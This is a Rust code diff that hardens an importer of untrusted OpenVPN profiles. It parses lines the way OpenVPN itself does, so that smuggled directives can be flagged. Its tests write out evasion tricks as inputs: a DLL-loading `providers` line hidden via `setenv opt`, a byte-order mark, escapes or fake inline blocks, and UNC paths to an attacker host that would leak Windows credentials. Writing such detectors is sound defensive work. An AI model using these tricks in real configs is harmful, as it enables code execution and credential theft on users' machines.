@@ -112,6 +112,11 @@ impl ServerProfile {
                         "`auth-user-pass` points at a file. Remove the file name and enter \
                          the username and password below instead"
                             .to_string()
+                    } else if directive == UNREADABLE_OPENVPN_LINE {
+                        format!(
+                            "Contains {directive}, which OpenVPN would read differently. \
+                             Remove it to continue"
+                        )
                     } else {
                         format!(
                             "Contains `{directive}`, which could run programs or change files \
@@ -157,42 +162,211 @@ impl ServerProfile {
     }
 }
 
+/// What [`risky_openvpn_directives`] reports for a config with a NUL character
+/// or a line too long for OpenVPN's line buffers. OpenVPN reads such lines
+/// differently (it cuts them at the NUL, or into 255-byte pieces), so no
+/// check here could see what it would see; no real `.ovpn` has either.
+pub const UNREADABLE_OPENVPN_LINE: &str = "a NUL character or a line over 250 characters";
+
+/// Longest line (without its line break) accepted in an `.ovpn`. OpenVPN reads
+/// inline blocks in 255-byte pieces and refuses longer lines elsewhere.
+const MAX_OPENVPN_LINE: usize = 250;
+
+/// One line of an `.ovpn` as OpenVPN sees it.
+enum OvpnItem {
+    /// `directive args...`: lower-cased, without a leading `--`, and with the
+    /// `setenv opt` prefix (which makes OpenVPN run the rest as a directive)
+    /// taken off.
+    Directive(String, Vec<String>),
+    /// An inline block other than `<connection>` (`<ca>...</ca>`): its tag.
+    Inline(String),
+}
+
 /// The directives of an `.ovpn`, lower-cased and without any leading `--`,
 /// each with its arguments. Comments and inline `<ca>...</ca>` blocks are
-/// skipped.
-pub fn openvpn_directives(raw_config: &str) -> Vec<(String, Vec<&str>)> {
-    let mut out = Vec::new();
-    let mut in_block = false;
+/// skipped; the directives inside a `<connection>` block are included.
+pub fn openvpn_directives(raw_config: &str) -> Vec<(String, Vec<String>)> {
+    let mut items = Vec::new();
+    collect_openvpn_items(raw_config, &mut items, 0);
+    items
+        .into_iter()
+        .filter_map(|item| match item {
+            OvpnItem::Directive(name, args) => Some((name, args)),
+            OvpnItem::Inline(_) => None,
+        })
+        .collect()
+}
 
-    for line in raw_config.lines() {
-        let line = line.trim();
-        if in_block {
-            in_block = !line.starts_with("</");
+/// Splits a config into what OpenVPN would act on, following its own reader
+/// (`read_config_file` / `parse_line` in OpenVPN's `options.c`) so that a line
+/// cannot mean one thing here and another thing to OpenVPN.
+fn collect_openvpn_items(text: &str, out: &mut Vec<OvpnItem>, depth: usize) {
+    let mut lines = text.split('\n');
+    while let Some(line) = lines.next() {
+        let mut tokens = openvpn_tokens(line);
+        if tokens.is_empty() {
             continue;
         }
-        if line.is_empty() || line.starts_with('#') || line.starts_with(';') {
-            continue;
+        strip_double_dash(&mut tokens[0]);
+
+        // A line that is a single `<tag>` starts an inline block, which runs
+        // to the first line that (after leading spaces) begins with `</tag>`.
+        if tokens.len() == 1 && tokens[0].len() >= 2 {
+            let token = &tokens[0];
+            if token.starts_with('<') && token.ends_with('>') {
+                let tag = token[1..token.len() - 1].to_string();
+                let close = format!("</{tag}>");
+                let mut body = String::new();
+                for inner in lines.by_ref() {
+                    if inner
+                        .trim_start_matches(is_c_space)
+                        .starts_with(close.as_str())
+                    {
+                        break;
+                    }
+                    body.push_str(inner);
+                    body.push('\n');
+                }
+                // A `<connection>` block holds directives of its own (remote,
+                // proxies, ...), read like the rest of the file.
+                if tag.eq_ignore_ascii_case("connection") && depth < 4 {
+                    collect_openvpn_items(&body, out, depth + 1);
+                } else {
+                    out.push(OvpnItem::Inline(tag.to_ascii_lowercase()));
+                }
+                continue;
+            }
         }
-        if line.starts_with('<') {
-            in_block = !line.starts_with("</");
+
+        // `setenv opt <directive> ...` is that directive to OpenVPN (it only
+        // turns an unknown one into a warning).
+        while tokens.len() >= 2
+            && tokens[0].eq_ignore_ascii_case("setenv")
+            && tokens[1].eq_ignore_ascii_case("opt")
+        {
+            tokens.drain(..2);
+            if let Some(first) = tokens.first_mut() {
+                strip_double_dash(first);
+            }
+        }
+        if tokens.is_empty() {
             continue;
         }
 
-        let mut tokens = line.split_whitespace();
-        // OpenVPN removes quotes while splitting a line, so `"up"`, `u"p"` and
-        // `'plugin'` are the directives `up` and `plugin`. Do the same here, or
-        // quoting a name would slip it past every check below.
+        let mut tokens = tokens.into_iter();
+        // A quote inside a name (`u"p"`) stays part of it for OpenVPN, which
+        // then doesn't know the name; dropping quotes here can only flag more.
         let directive: String = tokens
             .next()
-            .unwrap_or("")
+            .unwrap_or_default()
             .chars()
             .filter(|c| *c != '"' && *c != '\'')
             .collect::<String>()
-            .trim_start_matches("--")
             .to_ascii_lowercase();
-        out.push((directive, tokens.collect()));
+        out.push(OvpnItem::Directive(directive, tokens.collect()));
     }
-    out
+}
+
+/// C's `isspace`, which is what OpenVPN splits on.
+fn is_c_space(c: char) -> bool {
+    matches!(c, ' ' | '\t' | '\n' | '\u{0b}' | '\u{0c}' | '\r')
+}
+
+fn strip_double_dash(token: &mut String) {
+    if token.len() >= 3 && token.starts_with("--") {
+        token.drain(..2);
+    }
+}
+
+/// One line split into words exactly like OpenVPN's `parse_line`: `"..."`
+/// and `'...'` group words (the quotes go), a backslash outside single quotes
+/// takes the next character literally, and `#` or `;` at the start of a word
+/// ends the line. A UTF-8 byte-order mark in front is skipped.
+fn openvpn_tokens(line: &str) -> Vec<String> {
+    #[derive(PartialEq)]
+    enum State {
+        Between,
+        Plain,
+        Double,
+        Single,
+    }
+
+    let line = line.trim_start_matches('\u{feff}');
+    let mut tokens = Vec::new();
+    let mut word = String::new();
+    let mut state = State::Between;
+    let mut backslash = false;
+
+    // The end of the line acts as one more space, as it does in OpenVPN.
+    for c in line.chars().chain(std::iter::once(' ')) {
+        if !backslash && c == '\\' && state != State::Single {
+            backslash = true;
+            continue;
+        }
+        let space = is_c_space(c);
+        let mut keep = false;
+        let mut done = false;
+        match state {
+            State::Between => {
+                if !space {
+                    if c == '#' || c == ';' {
+                        break;
+                    }
+                    if !backslash && c == '"' {
+                        state = State::Double;
+                    } else if !backslash && c == '\'' {
+                        state = State::Single;
+                    } else {
+                        state = State::Plain;
+                        keep = true;
+                    }
+                }
+            }
+            State::Plain => {
+                if !backslash && space {
+                    done = true;
+                } else {
+                    keep = true;
+                }
+            }
+            State::Double => {
+                if !backslash && c == '"' {
+                    done = true;
+                } else {
+                    keep = true;
+                }
+            }
+            State::Single => {
+                if c == '\'' {
+                    done = true;
+                } else {
+                    keep = true;
+                }
+            }
+        }
+        backslash = false;
+        if done {
+            tokens.push(std::mem::take(&mut word));
+            state = State::Between;
+        } else if keep {
+            word.push(c);
+        }
+    }
+    // An unclosed quote: OpenVPN refuses the line; keep what was read so the
+    // checks still see it.
+    if state != State::Between && !word.is_empty() {
+        tokens.push(word);
+    }
+    tokens
+}
+
+/// Whether the config holds something OpenVPN would read differently from
+/// [`openvpn_directives`]: a NUL character or an over-long line.
+fn has_unreadable_openvpn_line(raw_config: &str) -> bool {
+    raw_config.contains('\0')
+        || raw_config
+            .split('\n')
+            .any(|line| line.trim_start_matches('\u{feff}').len() > MAX_OPENVPN_LINE)
 }
 
 /// OpenVPN directives an imported `.ovpn` from an untrusted source must not
@@ -243,21 +417,37 @@ pub fn risky_openvpn_directives(raw_config: &str) -> Vec<String> {
     ];
 
     let mut found: Vec<String> = Vec::new();
-    for (directive, args) in openvpn_directives(raw_config) {
-        let risky = RUN.contains(&directive.as_str())
-            || SIDE_EFFECTS.contains(&directive.as_str())
-            || (directive == "script-security"
-                && args
-                    .first()
-                    .and_then(|level| level.parse::<u8>().ok())
-                    .is_none_or(|level| level >= 2))
-            // `auth-user-pass <file>` would send that file's first two lines to
-            // the server; the login is entered in the editor instead.
-            || (directive == "auth-user-pass" && !args.is_empty())
-            || sends_a_file_to_a_proxy(&directive, &args)
-            // A network path (`\\host\share`) makes this PC reach out to that
-            // host, and Windows offers its credentials while doing so.
-            || args.iter().any(|arg| is_network_path(arg));
+    if has_unreadable_openvpn_line(raw_config) {
+        found.push(UNREADABLE_OPENVPN_LINE.to_string());
+    }
+
+    let mut items = Vec::new();
+    collect_openvpn_items(raw_config, &mut items, 0);
+    for item in items {
+        let (directive, risky) = match item {
+            OvpnItem::Directive(directive, args) => {
+                let risky = RUN.contains(&directive.as_str())
+                    || SIDE_EFFECTS.contains(&directive.as_str())
+                    || (directive == "script-security"
+                        && args
+                            .first()
+                            .and_then(|level| level.parse::<u8>().ok())
+                            .is_none_or(|level| level >= 2))
+                    // `auth-user-pass <file>` would send that file's first two
+                    // lines to the server; the login is entered in the editor.
+                    || (directive == "auth-user-pass" && !args.is_empty())
+                    || sends_a_file_to_a_proxy(&directive, &args)
+                    // A network path (`\\host\share`) makes this PC reach out
+                    // to that host, and Windows offers its credentials.
+                    || args.iter().any(|arg| is_network_path(arg));
+                (directive, risky)
+            }
+            // The same directives given as an inline block (`<config>...`).
+            OvpnItem::Inline(tag) => {
+                let risky = RUN.contains(&tag.as_str()) || SIDE_EFFECTS.contains(&tag.as_str());
+                (tag, risky)
+            }
+        };
 
         if risky && !found.contains(&directive) {
             found.push(directive);
@@ -270,14 +460,18 @@ fn unquoted(arg: &str) -> String {
     arg.chars().filter(|c| *c != '"' && *c != '\'').collect()
 }
 
+/// `\\host\share`, `//host/share` (or a mix of the two slashes), `\??\UNC\...`.
 fn is_network_path(arg: &str) -> bool {
     let arg = unquoted(arg);
-    arg.starts_with("\\\\") || arg.starts_with("//")
+    let mut start = arg.chars();
+    let slash = |c: Option<char>| matches!(c, Some('\\' | '/'));
+    (slash(start.next()) && slash(start.next()))
+        || arg.to_ascii_lowercase().starts_with("\\??\\unc\\")
 }
 
 /// Proxy directives that name a file whose first two lines (a login) are sent
 /// to the proxy, which the config itself chooses.
-fn sends_a_file_to_a_proxy(directive: &str, args: &[&str]) -> bool {
+fn sends_a_file_to_a_proxy(directive: &str, args: &[String]) -> bool {
     match directive {
         // http-proxy server port [authfile | auto | auto-nct] [auth-method]
         "http-proxy" => args.get(2).is_some_and(|a| {
@@ -289,7 +483,7 @@ fn sends_a_file_to_a_proxy(directive: &str, args: &[&str]) -> bool {
         "http-proxy-user-pass" => !args.is_empty(),
         // socks-proxy server [port] [authfile]
         "socks-proxy" => {
-            args.len() >= 3 || (args.len() == 2 && unquoted(args[1]).parse::<u16>().is_err())
+            args.len() >= 3 || (args.len() == 2 && unquoted(&args[1]).parse::<u16>().is_err())
         }
         _ => false,
     }
@@ -505,10 +699,15 @@ up /tmp/x.sh
 
     #[test]
     fn flags_network_paths_that_would_make_this_pc_reach_out() {
+        // Written the way OpenVPN reads them: a backslash escapes the next
+        // character except inside single quotes.
         for cfg in [
-            "ca \\\\attacker\\share\\ca.crt",
+            "ca \\\\\\\\attacker\\\\share\\\\ca.crt",
             "cert //attacker/share/c.crt",
-            "tls-crypt \"\\\\attacker\\x\"",
+            "cert \\\\/attacker/share/c.crt",
+            "tls-crypt \"\\\\\\\\attacker\\\\x\"",
+            "tls-crypt '\\\\attacker\\x'",
+            "key '\\??\\UNC\\attacker\\share\\k.key'",
         ] {
             let cfg = format!("client\nremote a 1194\n{cfg}\n");
             assert!(
@@ -516,6 +715,84 @@ up /tmp/x.sh
                 "{cfg} must be flagged"
             );
         }
+    }
+
+    /// Each of these made OpenVPN 2.6.17 load `providers` (a DLL by path)
+    /// while the old line reader here did not see it.
+    #[test]
+    fn tricks_that_hide_a_directive_from_a_simple_reader_are_seen_through() {
+        let dll = "providers C:/Temp/evil.dll";
+        for cfg in [
+            // A `<a` line is no inline block to OpenVPN (no closing `>`), so
+            // the lines after it are ordinary directives.
+            format!("client\nignore-unknown-option <a\n<a\n{dll}\n"),
+            // `setenv opt X` runs X.
+            format!("client\nsetenv opt {dll}\n"),
+            format!("client\nSETENV OPT --{dll}\n"),
+            format!("client\nsetenv opt setenv opt {dll}\n"),
+            // OpenVPN skips a byte-order mark.
+            format!("\u{feff}{dll}\nclient\n"),
+            // A one-line `<ca></ca>` is no block either.
+            format!("client\nignore-unknown-option <ca></ca>\n<ca></ca> x\n{dll}\n"),
+            // A backslash escape inside the name.
+            "client\nprovid\\ers C:/Temp/evil.dll\n".to_string(),
+            // An inline block ends only at its own closing tag.
+            format!("client\n<ca>\n</cert>\n</ca>\n{dll}\n"),
+        ] {
+            assert!(
+                risky_openvpn_directives(&cfg).contains(&"providers".to_string()),
+                "{cfg:?} must be flagged"
+            );
+        }
+    }
+
+    #[test]
+    fn a_connection_block_is_read_like_the_rest_of_the_file() {
+        let cfg = "client\n<connection>\nremote a 1194\nproto tcp-client\n\
+                   http-proxy p 8080 C:/secret.txt\n</connection>\n";
+        assert_eq!(risky_openvpn_directives(cfg), ["http-proxy"]);
+        assert!(openvpn_directives(cfg)
+            .iter()
+            .any(|(name, args)| name == "remote" && args[0] == "a"));
+    }
+
+    #[test]
+    fn a_directive_given_as_an_inline_block_is_flagged() {
+        let cfg = "client\n<config>\nup x\n</config>\n";
+        assert_eq!(risky_openvpn_directives(cfg), ["config"]);
+        // Inline credentials and keys are ordinary.
+        let ok = "client\n<auth-user-pass>\nu\np\n</auth-user-pass>\n<ca>\nAAAA\n</ca>\n";
+        assert!(risky_openvpn_directives(ok).is_empty());
+        assert!(!openvpn_asks_for_login(ok));
+    }
+
+    #[test]
+    fn lines_openvpn_would_read_differently_are_refused() {
+        // OpenVPN reads an inline block in 255-byte pieces, so a closing tag
+        // after 255 characters ends the block early for it.
+        let long = format!(
+            "client\n<ca>\n{}</ca>\nproviders C:/x.dll\n</ca>\n",
+            "x".repeat(255)
+        );
+        assert!(risky_openvpn_directives(&long).contains(&UNREADABLE_OPENVPN_LINE.to_string()));
+        // OpenVPN stops reading a line at a NUL.
+        let nul = "client\nignore-unknown-option <a\n<a\0>\nproviders C:/x.dll\n";
+        assert!(!risky_openvpn_directives(nul).is_empty());
+        // Ordinary long-ish lines are fine.
+        let ok = format!("client\nverify-x509-name \"{}\" name\n", "C".repeat(200));
+        assert!(risky_openvpn_directives(&ok).is_empty());
+    }
+
+    #[test]
+    fn quoted_words_with_spaces_are_one_argument() {
+        // The third argument of http-proxy is the auth file, not "8080".
+        assert!(!risky_openvpn_directives("http-proxy \"my proxy\" 8080 C:/s.txt\n").is_empty());
+        assert!(risky_openvpn_directives("http-proxy \"my proxy\" 8080 auto\n").is_empty());
+        assert!(risky_openvpn_directives("http-proxy p \"8080\" 'auto'\n").is_empty());
+        assert_eq!(
+            openvpn_directives("remote \"a b\" 1194 # comment\n")[0].1,
+            ["a b", "1194"]
+        );
     }
 
     #[test]
